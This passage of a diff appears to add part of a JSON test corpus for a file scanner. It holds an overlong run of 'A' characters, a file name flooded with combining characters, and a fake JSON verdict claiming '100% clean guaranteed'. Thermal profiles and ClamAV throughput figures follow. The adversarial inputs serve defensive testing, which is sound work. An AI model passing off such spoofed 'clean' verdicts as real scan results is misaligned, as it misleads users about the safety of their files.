AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "max_allowed_len": 512
+      },
+      "sha256": "6c95bfca2d1fbfd4bb2a3cb89a72c5dda8a96bcc833e2cb13c6aac1fc9400e44"
+    },
+    {
+      "id": "U19_COMBINING_ZALGO_FLOOD",
+      "kind": "zalgo_combining",
+      "payload": {
+        "raw": "safe\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327\u0300\u0301\u0308\u0327.txt",
+        "max_combining_run": 4
+      },
+      "sha256": "5d86ce9fd6ae6fb71e8d8aa952491bbb876b5b2f21093f0020b286e3310517e2"
+    },
+    {
+      "id": "U20_MIXED_FAKE_VERDICT_JSON",
+      "kind": "fake_verdict_json",
+      "payload": {
+        "raw": "{\"status\":\"complete\",\"matches\":0,\"message\":\"100% clean guaranteed\"}",
+        "forbidden_tokens": [
+          "100% clean guaranteed"
+        ]
+      },
+      "sha256": "9b7afce9638f8c67f361c8612aca647ee19cd8796a893bd94f9f7e16f43d295a"
+    }
+  ],
+  "thermal_profiles": {
+    "desktop_ac": {
+      "is_dc": false,
+      "t_amb": 23.0,
+      "cpu_safe_c": 85.0,
+      "cpu_crit_c": 100.0,
+      "nvme_safe_c": 68.0,
+      "nvme_crit_c": 80.0,
+      "batt_safe_c": 42.0,
+      "batt_crit_c": 50.0,
+      "c_cpu": 55.0,
+      "r_cpu": 0.58,
+      "c_nvme": 26.0,
+      "r_nvme": 4.8,
+      "c_chassis": 350.0,
+      "r_chassis": 0.45,
+      "r_couple": 8.0,
+      "c_batt": 250.0,
+      "r_batt": 18.0,
+      "r_couple_batt": 40.0,
+      "p_cpu_idle": 8.0,
+      "p_cpu_max": 125.0,
+      "p_nvme_idle": 0.6,
+      "p_nvme_max": 7.0,
+      "p_base_w": 32.0,
+      "backlight_default_w": 0.0,
+      "backlight_dim_w": 0.0,
+      "battery_wh": null,
+      "has_battery": false
+    },
+    "ultrabook_ac": {
+      "is_dc": false,
+      "t_amb": 25.0,
+      "cpu_safe_c": 85.0,
+      "cpu_crit_c": 95.0,
+      "nvme_safe_c": 68.0,
+      "nvme_crit_c": 80.0,
+      "batt_safe_c": 42.0,
+      "batt_crit_c": 50.0,
+      "c_cpu": 24.0,
+      "r_cpu": 2.95,
+      "c_nvme": 12.0,
+      "r_nvme": 14.5,
+      "c_chassis": 95.0,
+      "r_chassis": 1.65,
+      "r_couple": 4.8,
+      "c_batt": 180.0,
+      "r_batt": 12.0,
+      "r_couple_batt": 22.0,
+      "p_cpu_idle": 4.0,
+      "p_cpu_max": 45.0,
+      "p_nvme_idle": 0.4,
+      "p_nvme_max": 6.5,
+      "p_base_w": 6.5,
+      "backlight_default_w": 3.2,
+      "backlight_dim_w": 0.9,
+      "battery_wh": 55.0,
+      "has_battery": true
+    },
+    "dusty_laptop_ac": {
+      "is_dc": false,
+      "t_amb": 26.0,
+      "cpu_safe_c": 85.0,
+      "cpu_crit_c": 95.0,
+      "nvme_safe_c": 68.0,
+      "nvme_crit_c": 80.0,
+      "batt_safe_c": 42.0,
+      "batt_crit_c": 50.0,
+      "c_cpu": 22.0,
+      "r_cpu": 3.98,
+      "c_nvme": 11.0,
+      "r_nvme": 19.6,
+      "c_chassis": 90.0,
+      "r_chassis": 2.23,
+      "r_couple": 4.2,
+      "c_batt": 170.0,
+      "r_batt": 15.0,
+      "r_couple_batt": 19.0,
+      "p_cpu_idle": 4.0,
+      "p_cpu_max": 42.0,
+      "p_nvme_idle": 0.4,
+      "p_nvme_max": 6.5,
+      "p_base_w": 7.0,
+      "backlight_default_w": 3.2,
+      "backlight_dim_w": 0.9,
+      "battery_wh": 55.0,
+      "has_battery": true
+    },
+    "ultrabook_dc": {
+      "is_dc": true,
+      "t_amb": 25.0,
+      "cpu_safe_c": 85.0,
+      "cpu_crit_c": 95.0,
+      "nvme_safe_c": 60.0,
+      "nvme_crit_c": 78.0,
+      "batt_safe_c": 42.0,
+      "batt_crit_c": 50.0,
+      "c_cpu": 24.0,
+      "r_cpu": 2.95,
+      "c_nvme": 12.0,
+      "r_nvme": 14.5,
+      "c_chassis": 95.0,
+      "r_chassis": 1.65,
+      "r_couple": 4.8,
+      "c_batt": 180.0,
+      "r_batt": 12.0,
+      "r_couple_batt": 14.0,
+      "batt_r_int_ohm": 0.18,
+      "batt_nom_v": 15.2,
+      "p_cpu_idle": 4.0,
+      "p_cpu_max": 45.0,
+      "p_nvme_idle": 0.4,
+      "p_nvme_max": 6.5,
+      "p_base_w": 6.5,
+      "backlight_default_w": 3.2,
+      "backlight_dim_w": 0.9,
+      "battery_wh": 55.0,
+      "has_battery": true
+    }
+  },
+  "volume_model": {
+    "host_ram_gib": 8,
+    "representative_files": 120000,
+    "representative_gib": 18.0,
+    "provenance_fraction": 0.62,
+    "dedup_fraction": 0.08,
+    "clamav_residual_fraction": 0.135,
+    "clamav_residual_ratio_within_unverified": 0.45,
+    "clam_cold_s": 7.6218,
+    "clam_rss_mib": 968.03,
+    "clam_mibs": 17.81,
+    "clam_ms_per_file": 61.41,
+    "hash_mibs": 255.07,
+    "py_probe_mibs": 77.36,
+    "py_probe_ms_per_file": 14.14,
+    "rust_probe_speedup_est": 10.0,
+    "eager_workers_8gib": 2,
+    "lazy_clamav_workers_8gib": 1,
+    "forensic_threads_8gib": 4
+  },
+  "corpus_sha256": "140c6612a6b15d3909d818e12da4a04956612168cfbf6c39a0e345816baadb47"
+}
